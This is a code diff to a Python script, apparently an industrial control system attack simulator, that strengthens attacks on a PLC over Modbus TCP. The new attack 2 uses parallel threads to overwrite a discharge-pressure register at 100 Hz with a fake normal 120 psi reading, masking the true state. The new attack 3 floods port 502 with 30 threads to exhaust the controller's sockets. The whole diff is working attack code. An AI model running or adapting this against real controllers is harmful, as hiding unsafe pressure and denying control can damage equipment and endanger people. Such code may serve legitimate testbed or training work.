@@ -79,71 +79,111 @@ def attack_1(target_setpoint_psi=175.0, interval=1.0):
     with state_lock:
         attack_status_msg["1"] = "Stopped"
 
-def attack_2(spoof_psi=120.0, interval=0.3):
-    """Attack 2: Rapidly overwrites telemetry HR 0 with fake normal reading (120.0 psi)."""
-    scaled_spoof = int(spoof_psi * 10)
-    logging.info(f"[ATTACK-2 LOOP STARTED] Telemetry Spoofing fake={spoof_psi} psi (HR {HR_DISCH_PRESS})")
-    
+def _attack_2_worker_thread(worker_id, scaled_spoof):
+    """Sub-worker for Attack 2 to blast spoofed telemetry over persistent socket at high frequency."""
+    client = None
     while True:
         with state_lock:
             if not attack_flags["2"]:
                 break
         try:
-            client = ModbusTcpClient(PLC_HOST, port=PLC_PORT, timeout=1)
-            if client.connect():
-                wr = client.write_register(address=HR_DISCH_PRESS, value=scaled_spoof)
-                if not wr.isError():
-                    logging.warning(f"[ATTACK-2 RECURSIVE] Telemetry spoofed: {spoof_psi} psi")
-                    with state_lock:
-                        attack_status_msg["2"] = f"Active - Spoofing {spoof_psi} psi (Masking true state)"
-                else:
-                    logging.error(f"[ATTACK-2 ERROR] Write failed: {wr}")
-                    with state_lock:
-                        attack_status_msg["2"] = "Error writing Modbus register"
-                client.close()
-            else:
-                logging.error(f"[ATTACK-2 ERROR] Cannot connect to {PLC_HOST}:{PLC_PORT}")
-                with state_lock:
-                    attack_status_msg["2"] = f"Connection failed to {PLC_HOST}:{PLC_PORT}"
-        except Exception as e:
-            logging.error(f"[ATTACK-2 EXCEPTION] {e}")
-            with state_lock:
-                attack_status_msg["2"] = f"Exception: {e}"
+            if client is None or not client.is_socket_open():
+                client = ModbusTcpClient(PLC_HOST, port=PLC_PORT, timeout=1)
+                if not client.connect():
+                    time.sleep(0.2)
+                    continue
 
-        time.sleep(interval)
+            wr = client.write_register(address=HR_DISCH_PRESS, value=scaled_spoof)
+            if wr.isError():
+                client.close()
+                client = None
+        except Exception:
+            if client:
+                client.close()
+            client = None
+            time.sleep(0.1)
+            
+        time.sleep(0.01)  # 100 Hz per worker thread
+
+    if client:
+        client.close()
+
+def attack_2(spoof_psi=120.0, num_workers=4):
+    """Attack 2: Rapidly overwrites telemetry HR 0 with fake normal reading (120.0 psi)."""
+    scaled_spoof = int(spoof_psi * 10)
+    logging.info(f"[ATTACK-2 STARTED] High-Frequency Telemetry Spoofing ({num_workers} parallel workers @ 100 Hz)")
+    
+    workers = []
+    for wid in range(num_workers):
+        t = threading.Thread(target=_attack_2_worker_thread, args=(wid, scaled_spoof), daemon=True)
+        t.start()
+        workers.append(t)
+
+    while True:
+        with state_lock:
+            if not attack_flags["2"]:
+                break
+            attack_status_msg["2"] = f"ACTIVE (Ultra 100Hz Multi-Worker) - Overriding HR 0 with {spoof_psi} psi ({num_workers} threads)"
+        time.sleep(0.5)
+
+    for t in workers:
+        t.join(timeout=1.0)
+        
+    logging.info("[ATTACK-2 TERMINATED]")
+    with state_lock:
+        attack_status_msg["2"] = "Stopped"
 
     logging.info("[ATTACK-2 LOOP TERMINATED]")
     with state_lock:
         attack_status_msg["2"] = "Stopped"
 
-def attack_3(burst_size=50, interval=2.0):
-    """Attack 3: Continuously fires rapid-fire Modbus query bursts against port 502."""
-    logging.info(f"[ATTACK-3 LOOP STARTED] Traffic Flooding burst={burst_size}")
-    
+def _attack_3_flood_worker(worker_id):
+    """Sub-worker thread for Attack 3 to exhaust sockets and flood queries continuously."""
+    client = None
     while True:
         with state_lock:
             if not attack_flags["3"]:
                 break
         try:
+            # Open socket and execute rapid-fire queries without teardown to exhaust controller socket pool
             client = ModbusTcpClient(PLC_HOST, port=PLC_PORT, timeout=1)
             if client.connect():
-                success_count = sum(1 for _ in range(burst_size) if not client.read_holding_registers(address=0, count=10).isError())
-                logging.warning(f"[ATTACK-3 RECURSIVE] Burst complete: {success_count}/{burst_size} accepted")
-                with state_lock:
-                    attack_status_msg["3"] = f"Active - Flooding ({success_count}/{burst_size} accepted)"
+                for _ in range(30):
+                    with state_lock:
+                        if not attack_flags["3"]:
+                            break
+                    client.read_holding_registers(address=0, count=10)
+                # Hold socket connection briefly to saturate thread pool
+                time.sleep(0.05)
                 client.close()
             else:
-                logging.error(f"[ATTACK-3 ERROR] Cannot connect to {PLC_HOST}:{PLC_PORT}")
-                with state_lock:
-                    attack_status_msg["3"] = f"Connection failed to {PLC_HOST}:{PLC_PORT}"
-        except Exception as e:
-            logging.error(f"[ATTACK-3 EXCEPTION] {e}")
-            with state_lock:
-                attack_status_msg["3"] = f"Exception: {e}"
+                time.sleep(0.1)
+        except Exception:
+            if client:
+                client.close()
+            time.sleep(0.1)
 
-        time.sleep(interval)
+def attack_3(num_workers=30):
+    """Attack 3: Modbus Socket Exhaustion & Connection Flood (DoS - T0814)."""
+    logging.info(f"[ATTACK-3 STARTED] Modbus Socket Exhaustion & Connection Flood ({num_workers} parallel threads)")
+    
+    workers = []
+    for wid in range(num_workers):
+        t = threading.Thread(target=_attack_3_flood_worker, args=(wid,), daemon=True)
+        t.start()
+        workers.append(t)
 
-    logging.info("[ATTACK-3 LOOP TERMINATED]")
+    while True:
+        with state_lock:
+            if not attack_flags["3"]:
+                break
+            attack_status_msg["3"] = f"ACTIVE (DoS Socket Exhaustion) - {num_workers} parallel flooding workers saturating port {PLC_PORT}"
+        time.sleep(0.5)
+
+    for t in workers:
+        t.join(timeout=1.0)
+        
+    logging.info("[ATTACK-3 TERMINATED]")
     with state_lock:
         attack_status_msg["3"] = "Stopped"
 
